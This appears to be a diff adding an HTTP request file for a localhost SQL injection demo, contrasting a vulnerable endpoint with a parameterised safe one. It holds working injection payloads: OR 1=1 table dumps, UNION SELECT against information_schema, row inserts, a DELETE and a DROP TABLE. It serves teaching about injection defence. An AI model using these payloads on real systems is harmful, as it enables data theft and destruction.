@@ -1,0 +1,29 @@
+###
+GET  http://localhost:3000/name?first_name=Emily&last_name=Shaw&age=27
+
+### Return the whole table
+GET  http://localhost:3000/name?first_name=`' OR 1=1;  -- `&last_name=Shaw&age=27
+
+### Return nothing as parameterisation stops it
+GET  http://localhost:3000/name-safe?first_name=`' OR 1=1;  -- `&last_name=Shaw&age=27
+
+# Other examples
+
+# Get the table names and database name by pasting into the html name field
+`'; show tables; --`
+
+### Get metadata and search for "id": "COLUMNS", to get table columns and all table names from all databases
+http://localhost:3000/name?first_name=' UNION SELECT table_name,1,1,1 FROM information_schema.tables -- &last_name=x&age=1
+
+
+# As we know the table name now, we could insert our own data from the web page
+`';INSERT INTO names VALUES (DEFAULT,'tony','nicol', 25);  -- `
+
+### Or use the api
+GET  http://localhost:3000/name?first_name=`';INSERT INTO names VALUES (DEFAULT,'tony','nicol', 35);  -- `
+
+### We could delete someone or everyone
+GET  http://localhost:3000/name?first_name=`'; DELETE FROM names WHERE (`last_name` = 'nicol');  -- `
+
+### Or be really nasty and delete the whole table
+GET  http://localhost:3000/name?first_name=`'; drop table names; --`
